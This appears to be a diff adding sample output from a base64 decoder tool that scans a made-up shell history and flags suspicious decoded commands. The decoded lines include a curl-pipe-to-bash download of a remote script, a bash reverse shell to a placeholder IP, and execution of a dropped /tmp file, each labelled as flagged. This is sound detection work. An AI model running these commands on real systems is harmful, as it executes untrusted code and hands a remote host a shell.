@@ -1,0 +1,20 @@
+# example-output.txt - real output from my run. sample history is made up.
+
+$ python3 b64_decoder.py sample-history.txt
+line 5: aGVsbG8gd29ybGQ=
+  decodes to: hello world
+  looks harmless
+
+line 7: Y3VybCBodHRwOi8vMTkyLjAuMi41MC9wYXlsb2Fk...
+  decodes to: curl http://192.0.2.50/payload.sh | bash
+  FLAGGED: downloads and runs a script sight unseen
+
+line 10: YmFzaCAtaSA+JiAvZGV2L3RjcC8yMDMuMC4xMTMu...
+  decodes to: bash -i >& /dev/tcp/203.0.113.99/4444 0>&1
+  FLAGGED: bash reverse shell pattern
+
+line 12: Y2htb2QgK3ggL3RtcC91cGRhdGUuc2ggJiYgL3Rt...
+  decodes to: chmod +x /tmp/update.sh && /tmp/update.sh
+  FLAGGED: makes a dropped file executable
+
+done: 4 decodable blob(s), 3 flagged
